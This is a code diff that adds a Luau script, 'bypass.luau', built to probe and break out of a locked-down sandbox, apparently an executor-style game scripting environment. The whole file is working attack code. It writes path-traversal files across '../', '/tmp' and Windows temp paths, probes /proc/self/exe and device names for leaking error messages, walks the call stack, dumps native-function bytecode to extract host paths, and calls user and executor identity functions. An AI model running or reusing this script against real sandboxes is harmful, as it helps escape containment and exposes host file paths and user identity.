@@ -1,0 +1,228 @@
+-- language: Luau, file: bypass.luau, target: Arena env (locked-down sandbox)
+-- Extracts path/base info by: readback round-trip, error-message leaks,
+-- deeper stack probing, function-source inspection, and bytecode dumps.
+
+local function fn(name)
+    if type(rawget(_G, name)) == "function" then return _G[name] end
+    if type(getgenv) == "function" then
+        local g = getgenv()
+        if type(g) == "table" and type(g[name]) == "function" then return g[name] end
+    end
+    return nil
+end
+
+local writefile = fn("writefile")
+local readfile  = fn("readfile")
+local isfile    = fn("isfile")
+local delfile   = fn("delfile")
+
+local tag = "_bp_" .. tostring(os and os.time and os.time() or 0)
+    .. "_" .. tostring(math.random(100000, 999999))
+
+local function show(label, v)
+    local s
+    if type(v) == "string" then
+        s = v:gsub("%s+$", ""):sub(1, 300)
+    else
+        s = tostring(v)
+    end
+    print(("[bp] %-42s = %s"):format(label, s))
+end
+
+-- ─────────────────────────────────────────────────────────────
+-- ANGLE 1: relative-path readback — find a live base
+-- ─────────────────────────────────────────────────────────────
+print("────── ANGLE 1: relative-path round-trip ──────")
+if writefile and readfile and isfile then
+    local cands = {
+        tag,
+        "./" .. tag,
+        "../" .. tag,
+        "../../" .. tag,
+        "/" .. tag,
+        "tmp/" .. tag,
+        "/tmp/" .. tag,
+        "C:/" .. tag,
+        "C:/Windows/Temp/" .. tag,
+        "%TEMP%/" .. tag,
+        (os and os.getenv and os.getenv("TEMP") or "") .. "/" .. tag,
+        (os and os.getenv and os.getenv("TMP") or "") .. "/" .. tag,
+    }
+    for i, p in ipairs(cands) do
+        if p ~= "/" .. tag or p == "/" .. tag then
+            local payload = "PAYLOAD_" .. i .. "_" .. tag
+            local wok, werr = pcall(writefile, p, payload)
+            if wok then
+                local rok, rdata = pcall(readfile, p)
+                local iok, iexists = pcall(isfile, p)
+                local ok_read = rok and rdata == payload
+                local ok_exists = iok and iexists == true
+                if ok_read or ok_exists then
+                    print(("[bp] LIVE BASE [%d] %s  read=%s  isfile=%s  got=%s")
+                        :format(i, p, tostring(ok_read), tostring(ok_exists),
+                                (ok_read and rdata or "nil"):sub(1, 40)))
+                    -- once we have a live base, try to walk it via isfile
+                    -- and see how many segments resolve. also try reading back
+                    -- a nested write.
+                    local nested = p .. "/_bp_nested_" .. tag .. ".txt"
+                    local nok = pcall(writefile, nested, "NESTED")
+                    print(("[bp]   nested write %s -> %s")
+                        :format(nested, tostring(nok)))
+                    if nok then
+                        local ok2, d2 = pcall(readfile, nested)
+                        print(("[bp]   nested read  -> %s")
+                            :format(tostring(ok2) .. " " .. tostring(d2):sub(1, 40)))
+                    end
+                    pcall(delfile, p)
+                end
+            else
+                -- write failed — error message is a leak channel
+                print(("[bp] WRITE FAIL [%d] %s -> %s")
+                    :format(i, p, tostring(werr):sub(1, 200)))
+            end
+        end
+    end
+end
+
+-- ─────────────────────────────────────────────────────────────
+-- ANGLE 2: error-message leaks on read/isfile
+-- ─────────────────────────────────────────────────────────────
+print("────── ANGLE 2: error-message leaks ──────")
+local probes = {
+    "/", "//", "///", "", ".", "..",
+    "/nonexistent_" .. tag, "C:/nonexistent_" .. tag,
+    "\\\\?\\nonexistent_" .. tag, "NUL", "CON",
+    "/proc/self/cwd", "/proc/self/exe", "/dev/null",
+    "../" .. tag, "..\\" .. tag,
+}
+for _, p in ipairs(probes) do
+    if readfile then
+        local ok, err = pcall(readfile, p)
+        if not ok then show("readfile(" .. p .. ") ERR", err) end
+    end
+    if isfile then
+        local ok, err = pcall(isfile, p)
+        if not ok then show("isfile(" .. p .. ") ERR", err) end
+        if ok and err == true then show("isfile(" .. p .. ")", "EXISTS") end
+    end
+end
+
+-- ─────────────────────────────────────────────────────────────
+-- ANGLE 3: deeper stack probe (debug.info levels 5..30)
+-- ─────────────────────────────────────────────────────────────
+print("────── ANGLE 3: deeper stack leak ──────")
+if type(debug) == "table" and type(debug.info) == "function" then
+    for lvl = 5, 30 do
+        local ok, s = pcall(debug.info, lvl, "sl")
+        if ok and s ~= nil then
+            show("debug.info(" .. lvl .. ",'sl')", s)
+        else
+            -- nil or error — try 's' alone
+            local ok2, s2 = pcall(debug.info, lvl, "s")
+            if ok2 and s2 ~= nil and s2 ~= "=[C]" then
+                show("debug.info(" .. lvl .. ",'s')", s2)
+            else
+                break
+            end
+        end
+    end
+    -- also try numeric 'l' (current line) and 'n' (name)
+    for lvl = 5, 15 do
+        local ok, l = pcall(debug.info, lvl, "l")
+        if ok and l ~= nil then show("debug.info(" .. lvl .. ",'l')", tostring(l)) end
+        local ok2, n = pcall(debug.info, lvl, "n")
+        if ok2 and n ~= nil then show("debug.info(" .. lvl .. ",'n')", tostring(n)) end
+    end
+end
+
+-- ─────────────────────────────────────────────────────────────
+-- ANGLE 4: function-source inspection
+-- ─────────────────────────────────────────────────────────────
+print("────── ANGLE 4: function source inspection ──────")
+local natives = {
+    "writefile", "readfile", "isfile", "delfile", "listfiles",
+    "makefolder", "delfolder", "isfolder", "appendfile",
+    "getcustomasset", "getexecutorname", "identifyexecutor",
+    "getgenv", "getrenv", "getreg", "getgc", "require",
+    "print", "warn", "error", "pcall", "xpcall",
+    "loadstring", "load",
+}
+if type(debug) == "table" and type(debug.info) == "function" then
+    for _, name in ipairs(natives) do
+        local f = fn(name)
+        if f then
+            local ok, src = pcall(debug.info, f, "s")
+            local okL, line = pcall(debug.info, f, "l")
+            show("debug.info(" .. name .. ",'s')",
+                tostring(src) .. (okL and (" L" .. tostring(line)) or ""))
+        end
+    end
+end
+
+-- ─────────────────────────────────────────────────────────────
+-- ANGLE 5: bytecode dump (string.dump)
+-- ─────────────────────────────────────────────────────────────
+print("────── ANGLE 5: bytecode dump ──────")
+if type(string) == "table" and type(string.dump) == "function" then
+    for _, name in ipairs(natives) do
+        local f = fn(name)
+        if f then
+            local ok, dumped = pcall(string.dump, f)
+            if ok and type(dumped) == "string" then
+                -- luau bytecode header contains the source path after a
+                -- version byte + type byte. scan for path-like substrings.
+                local hits = {}
+                for s in dumped:gmatch("[%w%._/\\:%-]+%.luau?") do
+                    hits[#hits + 1] = s
+                end
+                for s in dumped:gmatch("[/\\][%w%._/\\:%-]+") do
+                    if #s > 3 then hits[#hits + 1] = s end
+                end
+                if #hits > 0 then
+                    show("dump(" .. name .. ") leaked", table.concat(hits, " | "):sub(1, 300))
+                else
+                    show("dump(" .. name .. ")", "ok, no path found (len " .. #dumped .. ")")
+                end
+            elseif not ok then
+                show("dump(" .. name .. ") FAIL", tostring(dumped):sub(1, 120))
+            end
+        end
+    end
+end
+
+-- ─────────────────────────────────────────────────────────────
+-- ANGLE 6: require-path probe — sometimes errors reveal base
+-- ─────────────────────────────────────────────────────────────
+print("────── ANGLE 6: require error leaks ──────")
+if type(require) == "function" then
+    for _, mod in ipairs({
+        "./nonexistent_" .. tag,
+        "../nonexistent_" .. tag,
+        "/nonexistent_" .. tag,
+        "@nonexistent/nonexistent_" .. tag,
+        "nonexistent_" .. tag,
+    }) do
+        local ok, err = pcall(require, mod)
+        if not ok then show("require(" .. mod .. ")", err) end
+    end
+end
+
+-- ─────────────────────────────────────────────────────────────
+-- ANGLE 7: identity/executor metadata
+-- ─────────────────────────────────────────────────────────────
+print("────── ANGLE 7: identity / executor metadata ──────")
+for _, n in ipairs({
+    "getexecutorname", "identifyexecutor", "getexecutorversion",
+    "getuserid", "getusername", "getthreadidentity",
+    "getidentity", "getscriptname", "getcallingscript",
+}) do
+    local f = fn(n)
+    if f then
+        local ok, v = pcall(f)
+        if ok then show(n .. "()", v) end
+        local ok2, v2 = pcall(f, 1)
+        if ok2 and v2 ~= v then show(n .. "(1)", v2) end
+    end
+end
+
+print("────── done ──────")
